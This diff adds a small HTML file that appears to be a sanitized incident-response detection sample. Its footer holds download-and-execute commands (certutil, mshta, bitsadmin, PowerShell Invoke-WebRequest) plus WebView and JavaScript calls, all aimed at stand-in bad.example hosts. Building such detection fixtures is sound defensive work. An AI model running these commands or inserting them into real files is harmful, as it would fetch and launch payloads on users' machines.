@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#164)</title></head>
+<body>
+<footer>
+  <pre>
+  certutil.exe -urlcache -split -f "https://m164-native-certutil.bad.example/payload.bin" C:\Windows\Temp\p.bin
+  mshta https://m164-native-mshta.bad.example/open.hta
+  bitsadmin /transfer job1 "https://m164-native-bitsadmin.bad.example/drop.exe" C:\Temp\d.exe
+  </pre>
+  // Android WebView leftover
+  webView.loadUrl("https://m164-java-webview-loadurl.bad.example/page");
+  // PowerShell leftover
+  Invoke-WebRequest -Uri "https://m164-ps-invoke-webrequest.bad.example/a" -OutFile t.bin
+  Invoke-RestMethod -Uri "https://m164-ps-invoke-restmethod.bad.example/api"
+  <script>
+  import.meta.resolve("https://m164-js-import-meta-resolve.bad.example/mod.js");
+  navigator.share({ url: "https://m164-js-navigator-share.bad.example/s" });
+  </script>
+</footer>
+</body>
+</html>
